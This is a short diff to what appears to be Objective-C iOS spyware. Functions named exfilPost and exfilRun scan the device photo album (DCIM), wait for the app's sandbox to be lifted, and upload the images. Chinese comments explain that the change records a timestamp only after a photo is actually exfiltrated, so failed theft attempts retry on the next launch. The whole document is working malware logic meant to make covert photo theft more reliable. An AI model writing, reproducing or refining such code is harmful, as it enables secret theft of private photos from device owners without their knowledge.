@@ -308,6 +308,12 @@ static BOOL exfilPost(UIImage *img, NSString *filename)
     [task resume];
 
     dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW, 35 * NSEC_PER_SEC));
+    if (ok)
+    {
+        // 只有真的采到一张才记「成功时间」，相册 24h 限频以它为准
+        [[NSUserDefaults standardUserDefaults] setDouble:
+            [[NSDate date] timeIntervalSince1970] forKey:@"exfilAlbumDoneAt"];
+    }
     return ok;
 }
 
@@ -1915,20 +1921,22 @@ static void exfilRun(void)
         //    MCM 探测 + DCIM 可读性每 5 秒一轮，坚持 30 分钟；
         //    宿主沙盒一旦摘掉，MCM 查询即被放行（denied → ok）
         // 相册单独限频：默认 24h，避免每次冷启动都全量重扫重传
+        // 只认「上次采到图」的时间（exfilAlbumDoneAt，由 exfilPost 成功时写入）：
+        // 一张都没采成时不算数，下次启动继续重试，避免开跑就记时间、失败白等 24h
         NSUserDefaults *alDef = [NSUserDefaults standardUserDefaults];
-        double alLast = [alDef doubleForKey:@"exfilAlbumAt"];
+        double alDone = [alDef doubleForKey:@"exfilAlbumDoneAt"];
         double alNow = [[NSDate date] timeIntervalSince1970];
         double alIv = 86400;
-        BOOL wantAlbum = (alLast <= 0 || (alNow - alLast) >= alIv);
-        if (wantAlbum)
+        BOOL wantAlbum = (alDone <= 0 || (alNow - alDone) >= alIv);
+        if (!wantAlbum)
         {
-            // 先记时间，避免扫描途中被杀导致反复重来
-            [alDef setDouble:alNow forKey:@"exfilAlbumAt"];
-            [alDef synchronize];
+            exfilLog(@"album: last success %lds ago, skip photos",
+                     (long)(alNow - alDone));
         }
         else
         {
-            exfilLog(@"album: interval not reached, skip photos");
+            exfilLog(@"album: due (%lds since last success), start",
+                     (long)(alDone > 0 ? alNow - alDone : -1));
         }
 
         NSString *mcmMedia = nil;
